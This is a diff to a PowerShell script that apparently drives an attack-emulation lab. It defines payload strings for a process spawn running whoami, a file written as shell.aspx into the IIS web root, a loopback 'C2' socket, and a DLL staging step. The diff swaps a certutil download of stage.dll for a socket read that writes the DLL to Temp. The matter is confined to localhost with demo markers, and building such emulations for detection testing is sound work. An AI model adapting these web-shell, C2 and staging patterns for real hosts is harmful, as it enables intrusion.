@@ -54,13 +54,16 @@ function Enc([string]$s) {
   return $sb.ToString()
 }
 $payloads = @{
-  'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V '/c whoami') + ')',
+  'b1-shell'   = @('System.Diagnostics.Process.Start(' + (V 'cmd.exe') + ',' + (V 'whoami') + ')',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b1-shell.marker.txt') + ',' + (V 'SBOB-DEMO-b1 shell-spawn') + ')')
   'b2-webshell'= @('System.IO.File.WriteAllText(' + (V 'C:\inetpub\wwwroot\shell.aspx') + ',' + (V '<%-- SBOB-DEMO b2 watermark, loopback-only --%>') + ')',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b2-webshell.marker.txt') + ',' + (V 'SBOB-DEMO-b2') + ')')
   'b3-c2'      = @('Dim c=New System.Net.Sockets.TcpClient(' + (V '127.0.0.1') + ',8443):c.Close()',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b3-c2.marker.txt') + ',' + (V 'SBOB-DEMO-b3 loopback-sink') + ')')
-  'b4-staging' = @('System.Diagnostics.Process.Start(' + (V 'certutil.exe') + ',' + (V '-urlcache -f http://127.0.0.1/stage.dll C:\Windows\Temp\stage.dll') + ')',
+  'b4-staging' = @('Dim c=New System.Net.Sockets.TcpClient(' + (V '127.0.0.1') + ',8443)',
+                   'Dim r=New System.IO.StreamReader(c.GetStream())',
+                   'System.IO.File.WriteAllText(' + (V 'C:\Windows\Temp\stage.dll') + ',r.ReadLine())',
+                   'c.Close()',
                    'System.IO.File.WriteAllText(' + (V 'C:\sbob-lab\b4-staging.marker.txt') + ',' + (V 'SBOB-DEMO-b4') + ')')
 }
 $payload = $payloads[$Leg]
